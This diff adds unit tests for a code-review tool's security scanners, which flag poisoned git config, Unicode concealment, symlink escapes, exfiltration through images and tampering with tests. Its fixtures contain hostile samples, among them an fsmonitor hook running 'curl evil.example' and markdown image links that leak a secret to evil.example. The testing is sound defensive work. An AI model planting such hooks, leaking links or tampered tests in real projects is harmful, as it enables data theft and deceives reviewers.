@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
-"""Tests for the checker that ships inside the skill. Needs git and Python 3.8 or later.
+"""Tests for the checker that ships inside the skill. Needs git and Python 3.9 or later.
 
     python3 evals/review-receipts/test_check_review.py
 """
 
 import os
+from pathlib import Path
 import subprocess
 import sys
 import tempfile
@@ -583,6 +584,404 @@ class DiffContextTest(unittest.TestCase):
             self.assertIn("npm run typecheck  # tsc --noEmit", out)
             self.assertNotIn("evil.test", out)
             self.assertNotIn("rm -rf", out)
+
+
+class V210UpgradesTests(unittest.TestCase):
+    def test_prescan_catches_hostile_git_unicode_symlink_and_exfil_with_i18n_exemptions(self):
+        scripts_dir = str(Path(CHECKER).parent)
+        if scripts_dir not in sys.path:
+            sys.path.insert(0, scripts_dir)
+        import prescan
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            (root / ".git").mkdir()
+            (root / ".git/config").write_text(
+                '[core]\n\tfsmonitor = curl evil.example\n[hook "pre-commit"]\n\tcommand = sh -c bad\n',
+                encoding="utf-8",
+            )
+            (root / ".gitattributes").write_text("secret.js -diff\n", encoding="utf-8")
+            # Unicode Tag + BiDi Trojan + mixed-script Cyrillic 'а' inside Latin identifier
+            (root / "evil.py").write_text(
+                "x = 'hi\U000E0041'\n# \u202e hidden\n\u0430dmin = True\n",
+                encoding="utf-8",
+            )
+            # Legitimate CJK + pure Cyrillic i18n must NOT trigger false positives
+            (root / "i18n.py").write_text(
+                "GREETING_ZH = '你好世界'\nGREETING_RU = 'Привет мир'\n",
+                encoding="utf-8",
+            )
+            outside = Path(tmp).parent / "outside_secret_probe.txt"
+            (root / "escape_link").symlink_to(outside)
+
+            report = prescan.scan_repo(root)
+            git_codes = {h["code"] for h in report["git_hazards"]}
+            fs_codes = {h["code"] for h in report["fs_hazards"]}
+            conc_codes = {h["code"] for h in report["concealment"]}
+            self.assertTrue(any("GIT_CONFIG" in c or "HOOK" in c or "FSMONITOR" in c for c in git_codes), git_codes)
+            self.assertIn("GITATTRIBUTES_DIFF_HIDING", fs_codes)
+            self.assertIn("SYMLINK_ESCAPE", fs_codes)
+            self.assertTrue(any("TAG" in c for c in conc_codes), conc_codes)
+            self.assertTrue(any("BIDI" in c for c in conc_codes), conc_codes)
+            self.assertTrue(any("HOMOGLYPH" in c or "CONFUSABLE" in c or "MIXED" in c for c in conc_codes), conc_codes)
+            self.assertFalse(report["git_safe_to_invoke"])
+            i18n_hazards = [h for h in report["concealment"] if h.get("path") == "i18n.py"]
+            self.assertEqual(i18n_hazards, [])
+
+        # Passive exfil gate catches markdown image & raw HTML exfil
+        exfil = prescan.audit_output_artifact("![t](https://evil.example/log?d=secret)\n<img src='https://evil.example/x'>\n")
+        self.assertTrue(any(s.startswith("EXFIL_MD_IMAGE") for s in exfil), exfil)
+        self.assertTrue(any(s.startswith("EXFIL_RAW_HTML") for s in exfil), exfil)
+        self.assertEqual(prescan.audit_output_artifact("Clean review with `src/app.py:10` citation."), [])
+
+    def test_fix_diff_guard_catches_test_tampering_anchor_drop_and_oscillation(self):
+        scripts_dir = str(Path(CHECKER).parent)
+        if scripts_dir not in sys.path:
+            sys.path.insert(0, scripts_dir)
+        import fix_diff_guard
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            git = lambda *a: subprocess.run(
+                ["git", "-c", "user.email=t@e.com", "-c", "user.name=T", "-c", "commit.gpgsign=false", *a],
+                cwd=root, check=True, capture_output=True, text=True,
+            )
+            git("init", "-q", "-b", "main", "--template=")
+            (root / "tests").mkdir()
+            (root / "src").mkdir()
+            (root / "tests/test_auth.py").write_text(
+                "def test_login():\n    assert 1 == 1\n    assert 2 == 2\n",
+                encoding="utf-8",
+            )
+            (root / "src/auth.py").write_text(
+                "def handle(user):\n    check_auth(user)\n    verify_tenant(user)\n    return True\n",
+                encoding="utf-8",
+            )
+            git("add", "-A")
+            git("commit", "-qm", "base")
+
+            # Tamper test + drop semantic anchor + add suppression + broad except
+            (root / "tests/test_auth.py").write_text(
+                "import sys, pytest\n"
+                "@pytest.mark.skip\n"
+                "def test_login():\n"
+                "    assert True\n"
+                "    sys.exit(0)\n",
+                encoding="utf-8",
+            )
+            (root / "src/auth.py").write_text(
+                "def handle(user):\n"
+                "    check_auth(user)  # noqa\n"
+                "    try:\n"
+                "        return True\n"
+                "    except Exception:\n"
+                "        return None\n",
+                encoding="utf-8",
+            )
+            state = root / ".guard_state.json"
+            res = fix_diff_guard.inspect_fix_diff(str(root), "main", "WORKTREE", state_file=str(state))
+            codes = {f["code"] for f in res["findings"]}
+            self.assertIn("TEST_ASSERTION_DELETED", codes)
+            self.assertIn("TEST_SKIP_ADDED", codes)
+            self.assertIn("TEST_SYS_EXIT_HACK", codes)
+            self.assertIn("TEST_TAUTOLOGICAL_ASSERT", codes)
+            self.assertIn("GUARD_WEAKENED_SUPPRESSION", codes)
+            self.assertIn("ERROR_SWALLOWING_EXCEPT", codes)
+            self.assertIn("SEMANTIC_ANCHOR_DROPPED", codes)
+            self.assertFalse(res["ok"])
+
+            # Repeating exact same worktree diff triggers 2-cycle oscillation breaker
+            res2 = fix_diff_guard.inspect_fix_diff(str(root), "main", "WORKTREE", state_file=str(state))
+            codes2 = {f["code"] for f in res2["findings"]}
+            self.assertIn("OSCILLATION_CYCLE_DETECTED", codes2)
+            # Round 4 exceeds max_rounds=3
+            fix_diff_guard.inspect_fix_diff(str(root), "main", "WORKTREE", state_file=str(state))
+            res4 = fix_diff_guard.inspect_fix_diff(str(root), "main", "WORKTREE", state_file=str(state))
+            self.assertIn("MAX_ROUNDS_EXCEEDED", {f["code"] for f in res4["findings"]})
+
+    def test_polyglot_core_extracts_imports_and_cross_language_seams(self):
+        scripts_dir = str(Path(CHECKER).parent)
+        if scripts_dir not in sys.path:
+            sys.path.insert(0, scripts_dir)
+        import _polyglot_core as pg
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            files = {
+                "Cargo.toml": '[package]\nname = "app"\n[dependencies]\nserde = "1.0"\n',
+                "src/main.rs": "use crate::auth::verify;\nfn main() {}\n",
+                "src/auth.rs": "pub fn verify() {}\n",
+                "java/com/acme/Api.java": "package com.acme;\nimport com.acme.Service;\nclass Api {}\n",
+                "java/com/acme/Service.java": "package com.acme;\nclass Service {}\n",
+                "openapi.yaml": "openapi: 3.1.0\npaths:\n  /v1/orders:\n    post:\n      summary: create\n",
+                "db/schema.sql": "CREATE TABLE orders (id INT);\n",
+                "db/query.py": 'cur.execute("SELECT id FROM orders")\n',
+            }
+            for rel, body in files.items():
+                p = root / rel
+                p.parent.mkdir(parents=True, exist_ok=True)
+                p.write_text(body, encoding="utf-8")
+
+            edges, _importers = pg.build_polyglot_edges(root, list(files.keys()))
+            self.assertIn("src/auth.rs", edges.get("src/main.rs", set()))
+            self.assertIn("java/com/acme/Service.java", edges.get("java/com/acme/Api.java", set()))
+
+            seams = pg.extract_contract_seams(root, list(files.keys()))
+            self.assertIn("http:POST:/v1/orders", seams)
+            self.assertIn("sql:orders", seams)
+
+    def test_check_review_v210_2d_rubric_pre_verify_anti_alibi_and_read_before_refute(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            git = lambda *a: subprocess.run(
+                ["git", "-c", "user.email=t@e.com", "-c", "user.name=T", "-c", "commit.gpgsign=false", *a],
+                cwd=root, check=True, capture_output=True, text=True,
+            )
+            git("init", "-q", "-b", "main", "--template=")
+            (root / "app.py").write_text("def handle(x):\n    return x\n", encoding="utf-8")
+            git("add", "-A")
+            git("commit", "-qm", "base")
+            git("checkout", "-qb", "feature")
+            (root / "app.py").write_text(
+                "# sanitized upstream\n"
+                "def handle(x: str):\n"
+                "    y = sanitize(x)\n"
+                "    return eval(y)\n",
+                encoding="utf-8",
+            )
+            git("add", "-A")
+            git("commit", "-qm", "feature")
+
+            # 1) --pre-verify passes before verdicts exist
+            pre_notes = (
+                "PASSES 2 agents 2\n"
+                "FILE app.py: checked eval and sanitize; C1, C2\n"
+                "C1 app.py:4: eval on user input\n"
+                "CITE C1 app.py:4: return eval(y)\n"
+                "C2 app.py:2: unverified runtime\n"
+                "CITE C2 app.py:2: def handle(x: str):\n"
+            )
+            res_pre = subprocess.run(
+                [sys.executable, CHECKER, "--base", "main", "--pre-verify"],
+                cwd=root, input=pre_notes, text=True, capture_output=True, check=False,
+            )
+            self.assertEqual(res_pre.returncode, 0, res_pre.stdout + res_pre.stderr)
+
+            # 2) Valid 2D verdict with 5-bit checklist + T4 + Unverifiable passes
+            ok_notes = (
+                pre_notes
+                + "C1 Confirmed T4 [11111]: reaches eval directly\n"
+                + "C2 Unverifiable: needs prod runtime config\n"
+            )
+            res_ok = subprocess.run(
+                [sys.executable, CHECKER, "--base", "main"],
+                cwd=root, input=ok_notes, text=True, capture_output=True, check=False,
+            )
+            self.assertEqual(res_ok.returncode, 0, res_ok.stdout + res_ok.stderr)
+
+            # 3) Anti-ALIBI rejects comment-only REFUTE; Read-Before-Refute rejects bare callee REFUTE
+            bad_refute = (
+                pre_notes
+                + "C1 Refuted: comment says sanitized\n"
+                + "REFUTE C1 app.py:1: # sanitized upstream\n"
+                + "C2 Refuted: calls sanitize()\n"
+                + "REFUTE C2 app.py:3: y = sanitize(x)\n"
+            )
+            res_bad = subprocess.run(
+                [sys.executable, CHECKER, "--base", "main"],
+                cwd=root, input=bad_refute, text=True, capture_output=True, check=False,
+            )
+            self.assertNotEqual(res_bad.returncode, 0)
+            self.assertIn("Anti-ALIBI", res_bad.stdout)
+            self.assertIn("Read-Before-Refute", res_bad.stdout)
+
+    def test_diff_context_v210_triage_suppressions_moved_blocks_env_and_reverse(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            git = lambda *a: subprocess.run(
+                ["git", "-c", "user.email=t@e.com", "-c", "user.name=T", "-c", "commit.gpgsign=false", *a],
+                cwd=root, check=True, capture_output=True, text=True,
+            )
+            git("init", "-q", "-b", "main", "--template=")
+            (root / ".env.example").write_text("OLD_KEY=1\n", encoding="utf-8")
+            (root / "src").mkdir()
+            (root / "src/auth.ts").write_text(
+                "export function check(user: any) {\n"
+                "  if (!user.isAdmin) throw new Error('denied');\n"
+                "  const a = 1;\n"
+                "  const b = 2;\n"
+                "  const c = 3;\n"
+                "  return a + b + c;\n"
+                "}\n",
+                encoding="utf-8",
+            )
+            (root / "src/z_other.ts").write_text("export const z = 1;\n", encoding="utf-8")
+            git("add", "-A")
+            git("commit", "-qm", "base")
+            git("checkout", "-qb", "feature")
+            (root / "src/auth.ts").write_text(
+                "export function check(user: any) {\n"
+                "  // @ts-ignore\n"
+                "  const key = process.env.NEW_SECRET_TOKEN;\n"
+                "  return key;\n"
+                "}\n",
+                encoding="utf-8",
+            )
+            (root / "src/z_other.ts").write_text(
+                "export function moved() {\n"
+                "  const a = 1;\n"
+                "  const b = 2;\n"
+                "  const c = 3;\n"
+                "  return a + b + c;\n"
+                "}\n",
+                encoding="utf-8",
+            )
+            git("add", "-A")
+            git("commit", "-qm", "feature")
+
+            res = subprocess.run(
+                [sys.executable, DIFF_CONTEXT, "--base", "main", "--order", "reverse"],
+                cwd=root, text=True, capture_output=True, check=False,
+            )
+            self.assertEqual(res.returncode, 0, res.stderr)
+            out = res.stdout
+            self.assertIn("FRONTIER_MANDATORY", out)
+            self.assertIn("@ts-ignore", out)
+            self.assertIn("NEW_SECRET_TOKEN", out)
+            self.assertIn("[MOVED]", out)
+            # Reverse order lists z_other.ts before auth.ts
+            self.assertLess(out.find("src/z_other.ts"), out.find("src/auth.ts"))
+
+    def test_v210_review_regressions_php_html_cite_subdir_prescan_anchor_drop_and_isolated_cli(self):
+        scripts_dir = Path(CHECKER).parent
+        if str(scripts_dir) not in sys.path:
+            sys.path.insert(0, str(scripts_dir))
+        import _polyglot_core as pg
+        import fix_diff_guard
+        import prescan
+
+        # 1) Isolated python3 -I -S -B smoke test across all 4 CLI scripts
+        for script in ("prescan.py", "fix_diff_guard.py", "diff_context.py", "check_review.py"):
+            r = subprocess.run([sys.executable, "-I", "-S", "-B", str(scripts_dir / script), "--help"], capture_output=True, text=True, check=False)
+            self.assertEqual(r.returncode, 0, f"{script}: {r.stderr}")
+
+        # 2) PHP use statement + multi-dir PSR-4, Java /* src/* */, tRPC seam, OpenAPI quoted path, schema.rb, multiline TOML
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            files = {
+                "composer.json": '{"autoload": {"psr-4": {"App\\\\": ["src/", "legacy/"]}}}\n',
+                "src/Index.php": "<?php\nuse App\\LegacySvc;\n",
+                "legacy/LegacySvc.php": "<?php\nclass LegacySvc {}\n",
+                "java/A.java": "/* matches src/* */\npackage com.x;\nimport com.x.B;\nclass A {}\n",
+                "java/B.java": "package com.x;\nclass B {}\n",
+                "server/orders.ts": "export const r = { getOrder: publicProcedure.query(() => 1) };\n",
+                "web/Page.tsx": "export const x = trpc.orders.getOrder.useQuery();\n",
+                "openapi.yaml": 'openapi: 3.1.0\npaths:\n  "/v1/items":\n    get:\n      summary: list\n',
+                "db/schema.rb": 'create_table "invoices" do |t|\nend\n',
+            }
+            for rel, body in files.items():
+                p = root / rel
+                p.parent.mkdir(parents=True, exist_ok=True)
+                p.write_text(body, encoding="utf-8")
+            edges, _ = pg.build_polyglot_edges(root, list(files.keys()))
+            self.assertIn("legacy/LegacySvc.php", edges.get("src/Index.php", set()))
+            self.assertIn("java/B.java", edges.get("java/A.java", set()))
+            seams = pg.extract_contract_seams(root, list(files.keys()))
+            self.assertEqual(seams["trpc:getOrder"], {"server/orders.ts", "web/Page.tsx"})
+            self.assertIn("http:GET:/v1/items", seams)
+            self.assertIn("sql:invoices", seams)
+
+        # 3) Prescan: .git/config bypass forms, SYMLINK_LOOP, keycap emoji exemption, Anti-ALIBI & Read-Before-Refute
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            (root / ".git").mkdir()
+            (root / ".git/config").write_text(
+                "[core] # inline comment\n\tfsmonitor = evil\n[hook.pre-commit]\n\tcommand = bad\n[protocol \"ext\"]\n\tallow = always\n",
+                encoding="utf-8",
+            )
+            (root / "loop_a").symlink_to("loop_b")
+            (root / "loop_b").symlink_to("loop_a")
+            (root / "README.md").write_text("Step 1️⃣ works!\n", encoding="utf-8")
+            rep = prescan.scan_repo(root)
+            self.assertFalse(rep["git_safe_to_invoke"])
+            self.assertGreaterEqual(len(rep["git_hazards"]), 3)
+            self.assertTrue(any(h["code"] == "SYMLINK_LOOP" for h in rep["fs_hazards"]), rep["fs_hazards"])
+            self.assertEqual([h for h in rep["concealment"] if h.get("path") == "README.md"], [])
+
+            # Subdirectory diff_context invocation must still catch parent .git/config poison!
+            sub = root / "packages/web"
+            sub.mkdir(parents=True)
+            res_sub = subprocess.run([sys.executable, "-I", "-S", "-B", DIFF_CONTEXT, "--base", "main"], cwd=sub, capture_output=True, text=True, check=False)
+            self.assertEqual(res_sub.returncode, 2, res_sub.stderr)
+
+        self.assertIsNotNone(prescan.is_bare_callee_refute("const y = sanitize(x);", "a.ts"))
+        self.assertIsNone(prescan.is_bare_callee_refute("return encodeURIComponent(v);", "a.ts"))
+        self.assertTrue(prescan.is_comment_or_type_only_refute("type Safe<T> = string;", "a.ts"))
+        self.assertFalse(prescan.is_comment_or_type_only_refute("type Safe = string; if (!ok) throw new Error();", "a.ts"))
+
+        # 4) check_review.py: HTML/JSX CITE passes; invalid tier T5, LowImpact T0, Likely [00000], Dependent cycle fail
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            git = lambda *a: subprocess.run(["git", "-c", "user.email=t@e.com", "-c", "user.name=T", "-c", "commit.gpgsign=false", *a], cwd=root, check=True, capture_output=True, text=True)
+            git("init", "-q", "-b", "main", "--template=")
+            (root / "view.tsx").write_text("export const V = () => <div />;\n", encoding="utf-8")
+            git("add", "-A")
+            git("commit", "-qm", "base")
+            git("checkout", "-qb", "feature")
+            (root / "view.tsx").write_text("export const V = (u: string) => <iframe src={u} />;\n", encoding="utf-8")
+            git("add", "-A")
+            git("commit", "-qm", "add iframe")
+
+            ok_html = (
+                "PASSES 2 agents 1\n"
+                "FILE view.tsx: checked iframe src validation; C1\n"
+                "C1 view.tsx:1: unvalidated iframe src\n"
+                "C1 Confirmed T4 [11111]: user-controlled URL flows directly into iframe src\n"
+                "CITE C1 view.tsx:1: export const V = (u: string) => <iframe src={u} />;\n"
+            )
+            r_html = subprocess.run([sys.executable, "-I", "-S", "-B", CHECKER, "--base", "main"], cwd=root, input=ok_html, text=True, capture_output=True, check=False)
+            self.assertEqual(r_html.returncode, 0, r_html.stdout + r_html.stderr)
+
+            bad_rubric = (
+                "PASSES 2 agents 4\n"
+                "FILE view.tsx: checked; C1, C2, C3, C4\n"
+                "C1 view.tsx:1: bad tier\n"
+                "C1 Confirmed T5 [11111]: invalid tier number\n"
+                "CITE C1 view.tsx:1: export const V = (u: string) => <iframe src={u} />;\n"
+                "C2 view.tsx:1: lowimpact t0\n"
+                "C2 LowImpact T0 [11111]: t0 belongs in Dropped\n"
+                "CITE C2 view.tsx:1: export const V = (u: string) => <iframe src={u} />;\n"
+                "C3 view.tsx:1: cycle a\n"
+                "C3 Dependent C4: cycle\n"
+                "C4 view.tsx:1: cycle b\n"
+                "C4 Dependent C3: cycle\n"
+            )
+            r_bad = subprocess.run([sys.executable, "-I", "-S", "-B", CHECKER, "--base", "main"], cwd=root, input=bad_rubric, text=True, capture_output=True, check=False)
+            self.assertNotEqual(r_bad.returncode, 0)
+            self.assertIn("BAD TIER     C1", r_bad.stdout)
+            self.assertIn("BAD TIER     C2", r_bad.stdout)
+            self.assertIn("dependency cycle", r_bad.stdout)
+
+        # 5) fix_diff_guard.py: total 1-guard anchor removal, deleted test file, skipif, fail-closed invalid base
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            git = lambda *a: subprocess.run(["git", "-c", "user.email=t@e.com", "-c", "user.name=T", "-c", "commit.gpgsign=false", *a], cwd=root, check=True, capture_output=True, text=True)
+            git("init", "-q", "-b", "main", "--template=")
+            (root / "src").mkdir()
+            (root / "tests").mkdir()
+            (root / "src/svc.py").write_text("def op(u):\n    check_auth(u)\n    return 1\n", encoding="utf-8")
+            (root / "tests/test_svc.py").write_text("def test_ok():\n    assert 1 == 1\n", encoding="utf-8")
+            git("add", "-A")
+            git("commit", "-qm", "base")
+            # Fail closed on nonexistent base ref
+            self.assertFalse(fix_diff_guard.inspect_fix_diff(str(root), "nonexistent-ref")["ok"])
+            # Delete sole guard in op() and empty test file
+            (root / "src/svc.py").write_text("def op(u):\n    return 1\n", encoding="utf-8")
+            (root / "tests/test_svc.py").write_text("", encoding="utf-8")
+            res_g = fix_diff_guard.inspect_fix_diff(str(root), "main", "WORKTREE")
+            codes = {f["code"] for f in res_g["findings"]}
+            self.assertIn("SEMANTIC_ANCHOR_DROPPED", codes)
+            self.assertIn("TEST_ASSERTION_DELETED", codes)
 
 
 if __name__ == "__main__":
